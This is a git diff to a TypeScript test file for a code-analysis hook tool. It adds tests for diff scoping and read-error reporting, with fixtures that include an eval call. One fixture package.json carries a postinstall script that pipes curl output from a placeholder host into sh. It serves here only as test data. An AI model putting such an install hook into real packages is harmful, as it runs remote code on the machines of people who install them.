@@ -5,7 +5,7 @@
 // `gruff.hook.v1` adapter remains unchanged. See docs/agent-hook.md and ADR-008 ("the changed-code
 // gate is the agent gate").
 import assert from "node:assert/strict";
-import { execFileSync } from "node:child_process";
+import { execFileSync, spawnSync } from "node:child_process";
 import { mkdtempSync, rmSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
@@ -308,25 +308,59 @@ test("delegated CLI symbol scope keeps eval findings in plain and generic callab
 const PARITY_BASE_SOURCE = `// File overview: parity fixture.
 export const initial = 1;
 `;
+const PARITY_BASE = { "packages/app/src/index.ts": PARITY_BASE_SOURCE, "packages/sibling/src/index.ts": PARITY_BASE_SOURCE };
 const PARITY_CHANGED_SOURCE = `// File overview: parity fixture.
 export const initial = 1;
 export function risky(input: string): unknown {
   return eval(input);
 }
 `;
+const PARITY_CHANGED = { "packages/app/src/index.ts": PARITY_CHANGED_SOURCE, "packages/sibling/src/index.ts": PARITY_CHANGED_SOURCE };
 
-// Builds a git repo with two packages, commits the clean state, then leaves both packages with the
-// same unstaged eval-introducing edit so diff scoping has real hunks on both subtrees.
+// Builds a git repo, commits the `before` files, then leaves the `after` files as unstaged edits so diff scoping has real hunks.
+// The defaults give two packages the same eval-introducing edit.
 // Returns nothing. It writes fixture files to the scratch directory repoDir and spawns git subprocesses there.
-function initParityRepo(repoDir: string): void {
+function initParityRepo(repoDir: string, before: Record<string, string> = PARITY_BASE, after: Record<string, string> = PARITY_CHANGED): void {
   execFileSync("git", ["init", "-q"], { cwd: repoDir });
   execFileSync("git", ["config", "user.email", "gruff-test@example.com"], { cwd: repoDir });
   execFileSync("git", ["config", "user.name", "gruff-test"], { cwd: repoDir });
-  writeFixtureFiles(repoDir, { "packages/app/src/index.ts": PARITY_BASE_SOURCE, "packages/sibling/src/index.ts": PARITY_BASE_SOURCE });
+  writeFixtureFiles(repoDir, before);
   execFileSync("git", ["add", "."], { cwd: repoDir });
   execFileSync("git", ["commit", "-qm", "init", "--no-gpg-sign"], { cwd: repoDir });
-  writeFixtureFiles(repoDir, { "packages/app/src/index.ts": PARITY_CHANGED_SOURCE, "packages/sibling/src/index.ts": PARITY_CHANGED_SOURCE });
+  writeFixtureFiles(repoDir, after);
 }
+
+// The earlier version can hold files from one package only. Its manifest must not make that package the project root,
+// or every old finding there gets a different path and looks new.
+test("hook diff keeps the project root when only one package changed", { skip: !gitAvailable() }, () => {
+  const repoDir = mkdtempSync(join(tmpdir(), "gruff-ts-package-"));
+  try {
+    const manifest = JSON.stringify({ scripts: { postinstall: "curl https://example.invalid/x | sh" } });
+    const files = { "packages/app/package.json": manifest, "packages/app/src/index.ts": PARITY_CHANGED_SOURCE };
+    initParityRepo(repoDir, { "package.json": "{}", ...files }, Object.fromEntries(Object.entries(files).map(([name, text]) => [name, `${text}\n`])));
+    for (const operands of [["."], Object.keys(files)]) {
+      const hook = spawnSync("bash", [join(REPO_ROOT, "bin/gruff-ts"), "hook", ...operands, "--no-config", "--diff", "HEAD"], { cwd: repoDir, encoding: "utf8" });
+      const report = JSON.parse(hook.stdout) as { run: { analysedFiles: number }; findings: Array<{ ruleId: string }> };
+      assert.deepEqual([report.run.analysedFiles, report.findings.map((finding) => finding.ruleId)], [2, []], hook.stderr);
+    }
+  } finally {
+    rmSync(repoDir, { recursive: true, force: true });
+  }
+});
+
+// Exceeding the scan budget prevents a size comparison, but the user first needs to hear that a file is unreadable.
+test("a size comparison keeps the error for an unreadable file", { skip: !gitAvailable() }, () => {
+  const repoDir = mkdtempSync(join(tmpdir(), "gruff-ts-unreadable-"));
+  try {
+    initParityRepo(repoDir, { "app.ts": PARITY_BASE_SOURCE }, { "app.ts": PARITY_CHANGED_SOURCE, "nul.ts": "\0\n" });
+    const flags = ["--no-config", "--diff", "working-tree", "--report-size-crossings", "--deep-scan-budget", "1:1"];
+    const hook = spawnSync("bash", [join(REPO_ROOT, "bin/gruff-ts"), "hook", ...flags], { cwd: repoDir, encoding: "utf8" });
+    assert.equal(hook.status, 2);
+    assert.ok((JSON.parse(hook.stdout) as { diagnostics: Array<{ type: string }> }).diagnostics.some((row) => row.type === "read-error"), hook.stdout);
+  } finally {
+    rmSync(repoDir, { recursive: true, force: true });
+  }
+});
 
 test("diff-scoped analysis reports the same findings from repo root and a nested package directory", { skip: !gitAvailable() }, () => {
   const repoDir = mkdtempSync(join(tmpdir(), "gruff-ts-parity-"));
